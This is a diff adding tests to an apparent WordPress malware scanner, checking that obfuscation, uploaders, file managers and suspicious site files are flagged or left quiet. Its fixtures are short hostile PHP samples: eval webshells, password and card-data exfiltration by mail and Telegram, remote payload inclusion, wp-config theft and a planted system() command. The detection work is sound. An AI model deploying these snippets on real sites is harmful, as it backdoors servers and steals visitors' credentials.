@@ -489,7 +489,7 @@ $newBad = [
     'variable variable' => ['<?php $a = "_GET"; $b = $$a; eval($b["c"]);', 'BEH-CODE-EXEC', 'critical'],
     'braced variable' => ['<?php $b = ${"_POST"}; eval($b["c"]);', 'BEH-CODE-EXEC', 'critical'],
     'globals source' => ['<?php $b = $GLOBALS["_COOKIE"]; eval($b["c"]);', 'BEH-CODE-EXEC', 'critical'],
-    'goto' => ['<?php goto a; b: echo 1; goto c; a: goto b; c: goto d; d: goto e; e: exit;', 'BEH-GOTO-OBFUSCATION', 'high'],
+    'goto' => ['<?php goto a; b: echo 1; goto c; a: goto b; c: goto d; d: goto e; e: exit;', 'OBFUSCATED-GOTO', 'high'],
     'data wrapper' => ['<?php include "data://text/plain;base64,eA==";', 'BEH-STREAM-LOADER', 'critical'],
     'split wrapper' => ['<?php $w = "compress." . "bzip2://"; include $w . "a.webp";', 'BEH-STREAM-LOADER', 'critical'],
     'load template wrapper' => ['<?php load_template("phar://x.jpg/a.php");', 'BEH-STREAM-LOADER', 'critical'],
@@ -506,7 +506,7 @@ $newGood = [
     'public read route' => ['<?php register_rest_route("x/v1", "/r", ["callback" => "go", "permission_callback" => "__return_true"]); function go() { return get_option("x"); }', 'BEH-OPEN-ROUTE', null],
     'guarded ajax' => ['<?php add_action("wp_ajax_nopriv_x", "go"); function go() { check_ajax_referer("n"); wp_create_user("a", "b"); }', 'BEH-OPEN-AJAX', null],
     'crawler check alone' => ['<?php $b = stripos($_SERVER["HTTP_USER_AGENT"], "Googlebot") !== false; echo $b ? 1 : 0;', 'BEH-CLOAKING', null],
-    'one goto' => ['<?php goto a; echo 1; a: echo 2;', 'BEH-GOTO-OBFUSCATION', null],
+    'one goto' => ['<?php goto a; echo 1; a: echo 2;', 'OBFUSCATED-GOTO', null],
     'plain php include' => ['<?php include __DIR__ . "/views/a.php";', 'BEH-INCLUDE-MEDIA', null],
     'ordinary file read' => ['<?php $d = file_get_contents(__DIR__ . "/a.jpg");', 'BEH-STREAM-LOADER', null],
 ];
@@ -547,6 +547,129 @@ check('js skimmer', in_array('JS-CARD-SKIMMER', $jsRules('document.addEventListe
 check('js payment form is quiet', $jsRules('var c = document.querySelector("#cardnumber").value; fetch("https://api.stripe.com/v1/tokens", {body: c});') === []);
 check('js ordinary atob is quiet', $jsRules('var d = atob(token); fetch("/api", {body: d});') === []);
 check('js ordinary redirect is quiet', $jsRules('window.location.href = "/thanks";') === []);
+
+// Obfuscation, uploaders, and file managers
+$obfuscated = [
+    'string offsets' => ['<?php $s = "abcdefghijklmnopqrstuvwxyz"; $f = $s[18].$s[24].$s[18].$s[19].$s[4].$s[12];', 'OBFUSCATED-STRING-OFFSETS'],
+    'arithmetic offsets' => ['<?php $f = $q[(105/15)].$q[(26-1)].$q[(9*2)].$q[(4+1)];', 'OBFUSCATED-STRING-OFFSETS'],
+    'char codes' => ['<?php $f = chr(115).chr(121).chr(115).chr(116);', 'OBFUSCATED-CHAR-CODES'],
+    'escaped text' => ['<?php $a = "\x73\x79\x73\x74\x65\x6d"; $b = "\145\170\145\143";', 'OBFUSCATED-ESCAPED-TEXT'],
+    'lookalike names' => ['<?php $O00O0_O__O = 1; $O_OO0O0_0_ = 2; $OOO0_O__00 = 3;', 'OBFUSCATED-NAMES'],
+    'indexed calls' => ['<?php $a = get(); $a[0]($x); $a[3]($y);', 'OBFUSCATED-INDEXED-CALLS'],
+    'packed' => ['<?php $d = gzinflate(base64_decode("' . str_repeat('QUJD', 60) . '"));', 'OBFUSCATED-PACKED'],
+    'scattered offsets' => ['<?php $a = $v[0] . "cou" . $v[21]; $b = $v[33] . "r:"; $c = $v[43] . "ice:"; $d = $v[1] . "hant" . $v[45];', 'OBFUSCATED-STRING-OFFSETS'],
+    'split base64' => ['<?php $a = base64_decode("ZX" . "Jyb3JfcmVwb3J" . "0aW5n");', 'OBFUSCATED-SPLIT-STRINGS'],
+    'padded name' => ['<?php $a = "fu..n..c..t..i..o..n.._..e..x..i..s..t..s";', 'OBFUSCATED-SPLIT-NAME'],
+    'percent-encoded blob' => ['<?php $s = "' . str_repeat('%0A%EF%12aK%91+', 400) . '";', 'OBFUSCATED-BLOB'],
+    'bare encoded blob' => ['<?php class A { public $d = "' . str_repeat('K8sQz', 1000) . '"; }', 'OBFUSCATED-BLOB'],
+    'blob' => ['<?php $d = "' . str_repeat('QUJD', 600) . '"; $x = base64_decode($d);', 'OBFUSCATED-BLOB'],
+];
+foreach ($obfuscated as $name => [$code, $rule]) {
+    $hit = array_values(array_filter($analyzer->analyze($code), function ($h) use ($rule) {
+        return $h['rule'] === $rule;
+    }))[0] ?? null;
+    check("obfuscation: {$name}", $hit !== null && $hit['severity'] === 'high' && $hit['category'] === 'obfuscated');
+}
+$notObfuscated = [
+    'hex color expansion' => ['<?php $hex = $hex[0] . $hex[0] . $hex[1] . $hex[1] . $hex[2] . $hex[2];', 'OBFUSCATED-STRING-OFFSETS'],
+    'byte swap' => ['<?php $v = $b[3] . $b[2] . $b[1] . $b[0];', 'OBFUSCATED-STRING-OFFSETS'],
+    'file signature' => ['<?php $a = "\x50\x4b\x03\x04"; $b = "\x89\x50\x4E\x47\x0D\x0A\x1A\x0A"; $c = "\x50\x4b\x05\x06";', 'OBFUSCATED-ESCAPED-TEXT'],
+    'regex range' => ['<?php preg_match("/[\x41-\x5A\x61-\x7A\x30-\x39]/", $a); preg_match("/[\x41-\x5A\x61-\x7A]/", $b);', 'OBFUSCATED-ESCAPED-TEXT'],
+    'numeric crypto names' => ['<?php $_1000000 = 1; $_10000000 = 2; $_100000000 = 3;', 'OBFUSCATED-NAMES'],
+    'binary char codes' => ['<?php $b = chr(0).chr(1).chr(2).chr(255);', 'OBFUSCATED-CHAR-CODES'],
+    'embedded png' => ['<?php $i = "iVBOR' . str_repeat('QUJD', 1200) . '";', 'OBFUSCATED-BLOB'],
+    'ordinary concat' => ['<?php $a = "wp" . "content" . "x"; $b = "a" . "b" . "c";', 'OBFUSCATED-SPLIT-STRINGS'],
+    'spaced words' => ['<?php $a = "s y s t e m status";', 'OBFUSCATED-SPLIT-NAME'],
+    'closure called' => ['<?php $get = function ($k) { return $_GET[$k] ?? ""; }; echo $get("a");', 'BEH-DYNAMIC-CALL'],
+];
+foreach ($notObfuscated as $name => [$code, $rule]) {
+    check("quiet on {$name}", severityOf($analyzer->analyze($code), $rule) === null);
+}
+check('fixed path through variable is not an open include', severityOf($analyzer->analyze('<?php $s = $_GET["s"]; $f = PLUGIN_DIR . "class-" . $s . ".php"; include_once($f);'), 'BEH-INCLUDE-REQUEST') === null);
+check('variable include is still high', severityOf($analyzer->analyze('<?php $f = $_GET["s"]; include $f;'), 'BEH-INCLUDE-REQUEST') === 'high');
+check('phar stub is quiet', severityOf($analyzer->analyze('<?php Phar::mapPhar("a.phar"); require_once "phar://a.phar/x.php";'), 'BEH-STREAM-LOADER') === null);
+$tools = [
+    'uploader' => ['<?php if ($_FILES) { move_uploaded_file($_FILES["f"]["tmp_name"], "./" . basename($_FILES["f"]["name"])); }', 'BEH-UPLOADER', 'high'],
+    'file manager' => ['<?php $d = $_GET["d"]; foreach (scandir($d) as $f) { echo $f; } if ($_POST["del"]) { unlink($_POST["del"]); } if ($_POST["to"]) { rename($_POST["from"], $_POST["to"]); } file_put_contents($_POST["p"], $_POST["c"]);', 'BEH-FILE-MANAGER', 'critical'],
+    'phishing handler' => ['<?php $m = "User: " . $_POST["user"]; $m .= "Password: " . $_POST["pass"]; mail("x@example.invalid", "log", $m);', 'BEH-CREDENTIAL-HARVEST', 'critical'],
+    'telegram exfil' => ['<?php $t = $_POST["email"] . $_POST["cvv"]; file_get_contents("https://api.telegram.org/bot1/sendMessage?text=" . $t);', 'BEH-CREDENTIAL-HARVEST', 'critical'],
+    'remote payload' => ['<?php $u = "https://raw.githubusercontent.com/x/y/master/gas.php"; $d = get($u); $f = fopen("/tmp/a.php", "w"); fwrite($f, $d); include "/tmp/a.php";', 'BEH-REMOTE-PAYLOAD', 'critical'],
+    'embedded webshell' => ['<?php $c = \'<?php eval($_POST["x"]); ?>\'; file_put_contents("../b.php", $c);', 'BEH-EMBEDDED-PAYLOAD', 'critical'],
+    'config theft' => ['<?php if ($_GET["ac"] !== "S3CR3T-2f9a") { return; } echo file_get_contents("/home/a/wp-config.php");', 'BEH-CONFIG-THEFT', 'critical'],
+    'unquoted user agent cloak' => ['<?php $b = mb_strtolower($_SERVER[HTTP_USER_AGENT]); if (strpos($b, "google")) { $c = curl_init(); $r = curl_exec($c); echo $r; }', 'BEH-CLOAKING', 'critical'],
+    'secret gate' => ['<?php if (!isset($_GET["ac"]) || $_GET["ac"] !== "S3CR3T-2f9a") { return; } if ($_SERVER["HTTP_X_TOOL"] !== "tok-77c1") { return; } echo 1;', 'BEH-SECRET-GATE', 'critical'],
+    'self delete' => ['<?php echo "ok"; unlink(__FILE__);', 'BEH-SELF-DELETE', 'high'],
+    'timestomp' => ['<?php touch("./a.php", time() - 60 * 60 * 24 * 90);', 'BEH-TIMESTOMP', 'high'],
+];
+foreach ($tools as $name => [$code, $rule, $severity]) {
+    check("detects {$name}", severityOf($analyzer->analyze($code), $rule) === $severity);
+}
+$safeTools = [
+    'upload with type check' => ['<?php $e = pathinfo($_FILES["f"]["name"], PATHINFO_EXTENSION); if (in_array($e, ["jpg"], true)) { move_uploaded_file($_FILES["f"]["tmp_name"], "a.jpg"); }', 'BEH-UPLOADER'],
+    'upload library' => ['<?php class U { function m($t) { move_uploaded_file($this->file, $t); } }', 'BEH-UPLOADER'],
+    'guarded file manager' => ['<?php if (!current_user_can("manage_options")) { die; } foreach (scandir($_GET["d"]) as $f) { echo $f; } unlink($_POST["del"]); rename($_POST["a"], $_POST["b"]);', 'BEH-FILE-MANAGER'],
+    'contact form' => ['<?php mail("owner@example.invalid", $_POST["subject"], $_POST["message"]);', 'BEH-CREDENTIAL-HARVEST'],
+    'readme url' => ['<?php $u = "https://raw.githubusercontent.com/x/y/main/README.md"; file_put_contents("a", $u);', 'BEH-REMOTE-PAYLOAD'],
+    'config check' => ['<?php if ($_GET["page"] === "settings") { echo file_exists(ABSPATH . "wp-config.php"); $d = file_get_contents("a.txt"); }', 'BEH-CONFIG-THEFT'],
+    'code sample in string' => ['<?php $c = "<?php echo 1; ?>"; file_put_contents("a.php", $c);', 'BEH-EMBEDDED-PAYLOAD'],
+    'ordinary page check' => ['<?php if ($_GET["page"] === "settings-2") { echo 1; }', 'BEH-SECRET-GATE'],
+    'guarded secret' => ['<?php if (!current_user_can("manage_options")) { die; } if ($_GET["a"] === "token-1" && $_GET["b"] === "token-2") { echo 1; }', 'BEH-SECRET-GATE'],
+    'cache touch' => ['<?php touch($file);', 'BEH-TIMESTOMP'],
+];
+foreach ($safeTools as $name => [$code, $rule]) {
+    check("quiet on {$name}", severityOf($analyzer->analyze($code), $rule) === null);
+}
+check('manifest with ABSPATH guard is data', Util::isDataOnlyPhp("<?php\nif ( ! defined( 'ABSPATH' ) ) {\n\texit; // Exit if accessed directly.\n}\nreturn [ 'handles' => [ 'a' ], 'version' => '1' ];\n"));
+check('guard does not excuse code', !Util::isDataOnlyPhp("<?php if ( ! defined( 'ABSPATH' ) ) { exit; } system('id'); return [];"));
+check('js stored redirect', in_array('JS-HIDDEN-REDIRECT', $jsRules('window.stop();var l=String.fromCharCode(104,116,116,112);document.location=l;'), true));
+check('js char-code text', in_array('OBFUSCATED-JS-CHARCODES', $jsRules('var u=String.fromCharCode(104,116,116,112,115,58,47,47,101,118,105,108,46,116,101,115,116);'), true));
+check('js app redirect is quiet', $jsRules('if (u) { location.href = decodeURIComponent(u); }') === []);
+
+$site3 = sys_get_temp_dir() . '/wptriage-test3-' . bin2hex(random_bytes(4));
+mkdir($site3);
+$client3 = new FakeClient();
+$version3 = "<?php\n\$wp_version = '6.0.1';\n";
+put($site3, 'wp-includes/version.php', $version3);
+$client3->coreFiles['wp-includes/version.php'] = ['md5' => [md5($version3)]];
+put($site3, 'login/index.php', "<?php echo 'kit';\n");
+put($site3, 'login/process.php', "<?php echo 'kit';\n");
+put($site3, 'blog/wp-includes/version.php', "<?php \$wp_version = '6.0';\n");
+put($site3, 'wp-content/cache/page.php', "<?php exit; ?>cached data\n");
+put($site3, 'wp-content/wp-rocket-config/site.php', "<?php \$a = 1;\n");
+put($site3, 'wp-content/languages/a.l10n.php', "<?php return ['messages' => ['a' => 'b']];\n");
+put($site3, 'wp-content/evil/x.php', "<?php echo 1;\n");
+foreach (range(1, 5) as $n) {
+    put($site3, "spam/page-{$n}.php", "<!DOCTYPE html><html><head><title>Page {$n}</title></head><body>x</body></html>");
+}
+put($site3, 'one/page.php', '<html><head><title>One</title></head></html>');
+put($site3, 'wp-content/themes/t3/style.css', "/* Theme Name: T3\nVersion: 1.0 */");
+put($site3, 'wp-content/themes/t3/assets/css/dynamic.css.php', "<?php echo 'body{}';\n");
+put($site3, 'wp-content/themes/t3/assets/js/app.asset.php', "<?php if ( ! defined( 'ABSPATH' ) ) { exit; } return ['version' => '1'];\n");
+put($site3, 'wp-content/themes/t3/data.dat', "<?php echo 1;\n");
+put($site3, 'wp-content/themes/t3/readme.txt', "Example: <?php echo 1; ?>\n");
+put($site3, 'wp-content/themes/t3/notes.txt', "<?php system(\$_GET['c']);\n");
+put($site3, 'wp-content/themes/t3/bin/tool', "#!/usr/bin/env php\n<?php echo 1;\n");
+put($site3, '.htaccess', "<FilesMatch \".(py|exe|php|PhP|suspected)$\">\nOrder Allow,Deny\nDeny from all\n</FilesMatch>\nAddType text/plain .php\nOptions Indexes FollowSymLinks Includes\nRewriteRule ^([a-z-]+)\\.html$ master.php?hl=$1 [L]\nDirectoryIndex hex.htm\n");
+put($site3, 'wp-content/uploads/.htaccess', "<Files *.php>\nDeny from all\n</Files>\n");
+put($site3, 'php.ini', "safe_mode = Off\ndisable_functions = NONE\n");
+$report3 = (new Scanner($client3, Indicators::load(dirname(__DIR__) . '/rules/indicators.json')))->scan(Site::detect($site3), null);
+$found3 = [];
+foreach ($report3->findings() as $finding) {
+    $found3[$finding->rule][$finding->path] = $finding->severity;
+}
+foreach ([['INV-UNKNOWN-FOLDER', 'login', 'medium'], ['INV-UNKNOWN-FOLDER', 'wp-content/evil', 'medium'], ['INV-UNKNOWN-FOLDER', 'wp-content/wp-rocket-config', 'low'], ['INV-UNKNOWN-FOLDER', 'blog', 'low'],
+    ['INV-DOORWAY-PAGES', 'spam', 'high'], ['INV-STATIC-PHP-PAGE', 'one', 'low'], ['INV-HIDDEN-PHP', 'wp-content/themes/t3/data.dat', 'medium'], ['INV-HIDDEN-PHP', 'wp-content/themes/t3/notes.txt', 'high'],
+    ['CFG-HTACCESS-LOCKOUT', '.htaccess', 'high'], ['CFG-HTACCESS-SOURCE', '.htaccess', 'high'], ['CFG-HTACCESS-SYMLINK', '.htaccess', 'high'], ['CFG-HTACCESS-DOORWAY', '.htaccess', 'medium'], ['CFG-HTACCESS-DIRINDEX', '.htaccess', 'medium'], ['CFG-INI-WEAKENED', 'php.ini', 'high']] as [$rule, $path, $severity]) {
+    check("reports {$rule} at {$path} as {$severity}", ($found3[$rule][$path] ?? null) === $severity);
+}
+check('guarded cache file not counted', !isset($found3['INV-UNKNOWN-FOLDER']['wp-content/cache']));
+check('language file not counted', !isset($found3['INV-UNKNOWN-FOLDER']['wp-content/languages']));
+check('uploads php block is good hardening', !isset($found3['CFG-HTACCESS-LOCKOUT']['wp-content/uploads/.htaccess']));
+check('css template in theme is quiet', !isset($found3['INV-DOUBLE-EXTENSION']['wp-content/themes/t3/assets/css/dynamic.css.php']));
+check('manifest in asset folder is quiet', !isset($found3['INV-CODE-IN-ASSET-DIR']['wp-content/themes/t3/assets/js/app.asset.php']));
+check('php example in readme is quiet', !isset($found3['INV-HIDDEN-PHP']['wp-content/themes/t3/readme.txt']));
+check('cli tool is quiet', !isset($found3['INV-HIDDEN-PHP']['wp-content/themes/t3/bin/tool']));
+removeTree($site3);
 
 // Phases 3-7 end to end
 $site2 = sys_get_temp_dir() . '/wptriage-test2-' . bin2hex(random_bytes(4));
